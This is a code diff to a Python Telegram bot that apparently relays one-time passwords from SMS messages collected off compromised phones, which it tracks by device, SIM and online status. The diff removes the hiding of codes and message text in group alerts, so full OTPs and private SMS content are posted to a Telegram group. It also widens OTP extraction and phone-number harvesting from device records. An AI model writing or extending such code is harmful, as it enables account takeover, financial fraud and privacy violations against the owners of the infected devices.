@@ -2,8 +2,8 @@
 #!/usr/bin/env python3
 """
 ╔══════════════════════════════════════════╗
-║        ZONEX X OTP BOT v7.0              ║
-║  Exact Era X Style Layout + Deep Fixes   ║
+║        ZONEX X OTP BOT v8.0              ║
+║  Exact Era X Style Layout (Fixed OTP & Phone)║
 ╚══════════════════════════════════════════╝
 """
 
@@ -296,7 +296,7 @@ def kb_channels(missing: list[str]) -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup(rows)
 
 # ══════════════════════════════════════════════════════════════════════════════
-#  ★★★ COUNTRY, PHONE MASKING & DETECTION (NEW) ★★★
+#  ★★★ FIXED: DEEP PHONE EXTRACTION & EXACT ERA X STYLE ★★★
 # ══════════════════════════════════════════════════════════════════════════════
 
 def get_country_str(phone: str) -> str:
@@ -304,14 +304,10 @@ def get_country_str(phone: str) -> str:
     clean = re.sub(r'\D', '', phone)
     if phone.startswith("+91") or (len(clean) == 10 and clean[0] in '6789'):
         return "India 🇮🇳"
-    elif phone.startswith("+92"):
-        return "Pakistan 🇵🇰"
-    elif phone.startswith("+880"):
-        return "Bangladesh 🇧🇩"
-    elif phone.startswith("+977"):
-        return "Nepal 🇳🇵"
-    elif phone.startswith("+94"):
-        return "Sri Lanka 🇱🇰"
+    elif phone.startswith("+92"): return "Pakistan 🇵🇰"
+    elif phone.startswith("+880"): return "Bangladesh 🇧🇩"
+    elif phone.startswith("+977"): return "Nepal 🇳🇵"
+    elif phone.startswith("+94"): return "Sri Lanka 🇱🇰"
     return "Unknown 🌐"
 
 def mask_phone(phone: str) -> str:
@@ -342,38 +338,35 @@ def _normalize_phone(ph) -> str:
 def _extract_phone(info: dict) -> str:
     if not isinstance(info, dict): return "—"
     
-    # Standard keys
+    # 1. Brute-force JSON stringify to find ANY 10 digit number in ANY nested field
+    try:
+        json_str = json.dumps(info)
+        # Regex to find 10 digit numbers starting with 6-9, optionally with +91
+        matches = re.findall(r'(?:\+?91|0)?[\s-]?([6-9]\d{9})\b', json_str)
+        if matches:
+            return _normalize_phone(matches[0])
+    except: pass
+    
+    # 2. Check standard keys
     keys = ("mobNo", "phoneNumber", "phone", "mobile", "Mobile", "phone_number", "PhoneNumber", "contact", "number", "msisdn")
     for k in keys:
         v = info.get(k)
-        if v is not None and str(v).strip():
+        if v:
             n = _normalize_phone(v)
             if n != "—": return n
             
-    # Deep Scan
-    for k, v in info.items():
-        if isinstance(v, str):
-            clean_str = re.sub(r'[\s\-\(\)]', '', v)
-            match = re.search(r'(?:\+91|0)?[6-9]\d{9}\b', clean_str)
-            if match:
-                n = _normalize_phone(match.group(0))
-                if n != "—": return n
-                
+    # 3. Check SIMs array
     sims = info.get("sims") or {}
     sim_list = sims if isinstance(sims, list) else list(sims.values())
     for sim in sim_list:
         if not isinstance(sim, dict): continue
         for k in keys:
             v = sim.get(k)
-            if v is not None and str(v).strip():
+            if v:
                 n = _normalize_phone(v)
                 if n != "—": return n
                 
     return "—"
-
-def _has_valid_phone(info: dict) -> bool:
-    if not isinstance(info, dict): return False
-    return _extract_phone(info) != "—"
 
 def _is_online_fb(info: dict) -> bool:
     if not isinstance(info, dict): return False
@@ -409,7 +402,7 @@ def _build_device_record(info: dict, dev_id: str) -> dict:
     }
 
 # ══════════════════════════════════════════════════════════════════════════════
-#  ★★★ EXACT ERA X STYLE ALERT & FETCH ★★★
+#  ★★★ EXACT ERA X ALERT & FETCH ★★★
 # ══════════════════════════════════════════════════════════════════════════════
 
 async def fb_get(url: str, path: str, key: str = "") -> Optional[dict]:
@@ -431,13 +424,16 @@ async def send_group_alert(bot, info: dict, msg_data: dict):
     masked_phone = mask_phone(phone)
     device_name = info.get('name', 'Unknown Device')
     
-    # EXACT GROUP LAYOUT
+    # Show OTP and Message exactly like Era X
+    otp_val = msg_data.get('otp', 'Not Found')
+    msg_text = msg_data.get('msg', '')
+    
     alert_text = (
         "⚡ <b>𝐎𝐓𝐏 𝐆𝐑𝐎𝐔𝐏 𝐀𝐋𝐄𝐑𝐓</b> ⚡\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
         "🔐 <b>𝐕𝐄𝐑𝐈𝐅𝐈𝐂𝐀𝐓𝐈𝐎𝐍 𝐂𝐎𝐃𝐄</b>\n\n"
-        "\"<b>[Code Hidden]</b>\"\n\n"
+        f"\"<b>{otp_val}</b>\"\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
         f"🌍 <b>𝐂𝐎𝐔𝐍𝐓𝐑𝐘</b>\n{country_str}\n\n"
@@ -446,8 +442,8 @@ async def send_group_alert(bot, info: dict, msg_data: dict):
         f"🕒 <b>𝐓𝐈𝐌𝐄</b>\n{msg_data.get('time', '—')}\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
-        "💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n"
-        "<i>Private message hidden for security.</i>\n\n"
+        f"💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n"
+        f"{html.escape(msg_text)}\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
         f"🤖 {BOT_DEV}\n"
@@ -570,6 +566,7 @@ def resolve_label(esc: str) -> str:
 
 # ─── OTP parsing ──────────────────────────────────────────────────────────────
 def extract_otp(text: str) -> Optional[str]:
+    # Exact OTP keyword matchers
     pats = [
         r'(?:OTP|One[\s\-]?Time[\s\-]?Password)\s*(?:is|:|\s)\s*(\d{4,8})',
         r'(\d{4,8})\s+(?:is\s+)?(?:your|the)\s+(?:OTP|One[\s\-]?Time)',
@@ -578,18 +575,22 @@ def extract_otp(text: str) -> Optional[str]:
         r'(?:your|the)\s+(?:OTP|code|PIN|passcode)\s+(?:is\s+)?(\d{4,8})',
         r'(?:PIN|pin)\s*[:\-]\s*(\d{4,8})',
         r'\b(\d{6})\s+(?:is\s+)?(?:your|the|this)\b',
-        r'(?:is|:)\s+(\d{6})\b', r'(?:is|:)\s+(\d{4})\b', r'(?:is|:)\s+(\d{8})\b', r'(?:is|:)\s+(\d{5})\b',
+        r'(?:is|:)\s+(\d{6})\b', r'(?:is|:)\s+(\d{4})\b', r'(?:is|:)\s+(\d{8})\b',
         r'(?:use|enter|share)\s+(?:this\s+)?(?:OTP|code)\s*[:\-]?\s*(\d{4,8})',
         r'(?:do not|dont|never)\s+share.*?(\d{6})',
         r'(?:do not|dont|never)\s+share.*?(\d{4})',
-        r'(?:do not|dont|never)\s+share.*?(\d{8})',
         r'valid\s+for.*?(\d{6})', r'expires?\s+in.*?(\d{6})',
-        r'\b(\d{6})\b', r'\b(\d{8})\b', r'\b(\d{5})\b', r'\b(\d{4})\b',
     ]
     skip = {'2023','2024','2025','2026','2027','2028','2029','2030','1234','0000','1111','2222','3333','4444','5555','6666','7777','8888','9999','12345','123456','000000','111111'}
+    
     for p in pats:
         m = re.search(p, text, re.IGNORECASE)
         if m and m.group(1) not in skip: return m.group(1)
+        
+    # Fallback: Grab ANY 4-8 digit number (Matches Era X challan behavior)
+    m = re.search(r'\b(\d{4,8})\b', text)
+    if m and m.group(1) not in skip: return m.group(1)
+    
     return None
 
 def _parse_ts_dt(ts) -> Optional[datetime]:
@@ -666,13 +667,12 @@ def txt_otp_alert(label: str, dev_id: str, e: dict, info: dict) -> str:
     phone = info.get('phone', '—')
     country_str = get_country_str(phone)
     
-    # EXACT PRIVATE LAYOUT (FULL DETAILS)
     return (
         "⚡ <b>𝐎𝐓𝐏 𝐀𝐋𝐄𝐑𝐓</b> ⚡\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
         "🔐 <b>𝐕𝐄𝐑𝐈𝐅𝐈𝐂𝐀𝐓𝐈𝐎𝐍 𝐂𝐎𝐃𝐄</b>\n\n"
-        f"\"<b><code>{e['otp']}</code></b>\"\n\n"
+        f"\"<b>{e['otp']}</b>\"\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
         f"🌍 <b>𝐂𝐎𝐔𝐍𝐓𝐑𝐘</b>\n{country_str}\n\n"
@@ -681,7 +681,7 @@ def txt_otp_alert(label: str, dev_id: str, e: dict, info: dict) -> str:
         f"🕒 <b>𝐓𝐈𝐌𝐄</b>\n{e['time']}\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
-        f"💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n<i>{html.escape(msg_text)}</i>\n\n"
+        f"💬 <b>𝐌𝐄𝐒𝐒𝐀𝐆𝐄</b>\n{html.escape(msg_text)}\n\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "—\n\n"
         f"🤖 {BOT_DEV}\n"
